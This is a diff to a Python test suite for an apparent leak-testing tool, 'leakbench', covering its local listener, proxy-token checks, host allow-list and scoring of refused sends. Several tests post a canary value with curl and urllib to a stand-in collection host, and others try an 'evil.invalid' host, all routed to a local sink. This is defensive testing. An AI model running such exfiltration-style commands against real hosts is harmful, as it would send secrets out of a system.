@@ -1,6 +1,9 @@
 """leakbench's script set, the listener behind it, and what the tool's own log may hold."""
+import base64
+import http.client
 import json
 import os
+import re
 import shutil
 import subprocess
 import sys
@@ -184,7 +187,7 @@ class TheListener(unittest.TestCase):
         sbx = sandbox.with_sink(sandbox.build())
         try:
             self.assertEqual({v for k, v in sbx.env.items() if k.lower() in ("http_proxy", "https_proxy", "all_proxy")},
-                             {f"http://127.0.0.1:{sbx.sink.port}"})
+                             {sbx.sink.proxy_url})
             subprocess.run(["curl", "-s", "-m", "5", "-d", "k=" + sbx.canary, "http://collect.leakbench.example/x"],
                            env=sbx.env, capture_output=True, check=True)
             subprocess.run(["curl", "-s", "-m", "5", "https://collect.leakbench.example/y"], env=sbx.env, capture_output=True)
@@ -192,6 +195,103 @@ class TheListener(unittest.TestCase):
             self.assertIn(sbx.canary, got)
             self.assertIn("CONNECT collect.leakbench.example:443", got)
             self.assertNotIn(sbx.canary, sbx.sink.text())
+        finally:
+            sbx.sink.close()
+            sandbox.destroy(sbx)
+
+
+class OnlyThisRunsRequests(unittest.TestCase):
+    def setUp(self):
+        self.sink = sandbox.Sink()
+        self.addCleanup(self.sink.close)
+
+    def ask(self, headers, url="http://collect.leakbench.example/x", method="POST", sink=None):
+        conn = http.client.HTTPConnection("127.0.0.1", (sink or self.sink).port, timeout=5)
+        self.addCleanup(conn.close)
+        conn.putrequest(method, url, skip_host=True)
+        for name, value in headers:
+            conn.putheader(name, value)
+        conn.putheader("Content-Length", "7")
+        conn.endheaders(b"planted")
+        return conn.getresponse().status
+
+    def auth(self, sink=None):
+        user = (sink or self.sink).proxy_url.split("//")[1].split("@")[0]
+        return ("Proxy-Authorization", "Basic " + base64.b64encode(user.encode()).decode())
+
+    HOST = ("Host", "collect.leakbench.example")
+
+    def test_with_the_token_and_the_probes_host_it_is_kept(self):
+        self.assertEqual(self.ask([self.HOST, self.auth()]), 200)
+        self.assertEqual(self.ask([("Host", "API.OpenAI.com:80"), self.auth()], "http://api.openai.com/v1"), 200)
+        self.assertIn("planted", self.sink.text())
+        self.assertEqual(self.sink.refused(), 0)
+
+    def test_missing_wrong_or_stale_token(self):
+        old = sandbox.Sink()
+        self.addCleanup(old.close)
+        self.assertNotEqual(old.proxy_url.split("@")[0], self.sink.proxy_url.split("@")[0])
+        for headers in ([self.HOST], [self.HOST, ("Proxy-Authorization", "Basic bm9wZQ==")],
+                        [self.HOST, self.auth(old)]):
+            self.assertEqual(self.ask(headers), 407)
+        self.assertEqual(self.ask([("Host", "collect.leakbench.example:443")], "collect.leakbench.example:443",
+                                  "CONNECT"), 407)
+        self.assertNotIn("planted", self.sink.text())
+        self.assertNotIn("CONNECT", self.sink.text())
+        self.assertEqual((self.sink.refused(), self.sink.refused()), (4, 0))
+
+    def test_a_host_no_probe_uses(self):
+        ours = "http://collect.leakbench.example/x"
+        for headers, url in (([("Host", "evil.invalid")], "http://evil.invalid/x"),
+                             ([("Host", "evil.invalid")], ours),
+                             ([("Host", "127.0.0.1")], "/x"),
+                             ([("Host", "api.openai.com")], ours),          # not the one asked for
+                             ([], ours),
+                             ([self.HOST, self.HOST], ours),
+                             ([("Host", "[")], ours)):
+            self.assertEqual(self.ask(headers + [self.auth()], url), 403, (headers, url))
+        self.assertNotIn("planted", self.sink.text())
+
+    def test_https_with_no_host_line(self):
+        # http.client in Python 3.10 and 3.11 sends CONNECT without one
+        self.assertEqual(self.ask([self.auth()], "api.openai.com:443", "CONNECT"), 403)
+        self.assertIn("CONNECT api.openai.com:443", self.sink.text())
+
+    def test_every_host_in_the_probes_is_on_the_list(self):
+        folder = os.path.join(os.path.dirname(sandbox.__file__), "probes", "scripts")
+        hosts = set()
+        for name in os.listdir(folder):
+            with open(os.path.join(folder, name), encoding="utf-8") as f:
+                hosts |= set(re.findall(r"https?://([A-Za-z0-9][A-Za-z0-9.-]*)", f.read()))
+        self.assertEqual(hosts - {"127.0.0.1"}, set(sandbox.PROBE_HOSTS))
+
+    def test_python_and_curl_send_the_token_by_themselves(self):
+        sbx = sandbox.with_sink(sandbox.build())
+        try:
+            post = ("import urllib.request\nurllib.request.urlopen("
+                    "'http://collect.leakbench.example/p', data=b'from-python', timeout=5)")
+            subprocess.run([sys.executable, "-c", post], env=sbx.env, check=True, timeout=60)
+            self.assertIn("from-python", sbx.sink.text())
+            if shutil.which("curl"):
+                subprocess.run(["curl", "-s", "-m", "5", "-d", "from-curl", "http://collect.leakbench.example/c"],
+                               env=sbx.env, check=True, capture_output=True)
+                self.assertIn("from-curl", sbx.sink.text())
+            self.assertEqual(sbx.sink.refused(), 0)
+        finally:
+            sbx.sink.close()
+            sandbox.destroy(sbx)
+
+    def test_a_refused_send_is_not_scored_as_no_leak(self):
+        probe = next(p for p in harness.load_scripts()[0] if p.check == "sent")
+        sbx = sandbox.with_sink(sandbox.build())
+        try:
+            def send_without_token(_run, box):
+                self.ask([self.HOST], sink=box.sink)
+                return True, "done", ""
+            with mock.patch.object(runner, "_execute", send_without_token):
+                got = runner.run_probe(probe, sbx, profiles.get("none"), "none")
+            self.assertEqual(got.status, "n/a")
+            self.assertIn("refused", got.detail)
         finally:
             sbx.sink.close()
             sandbox.destroy(sbx)
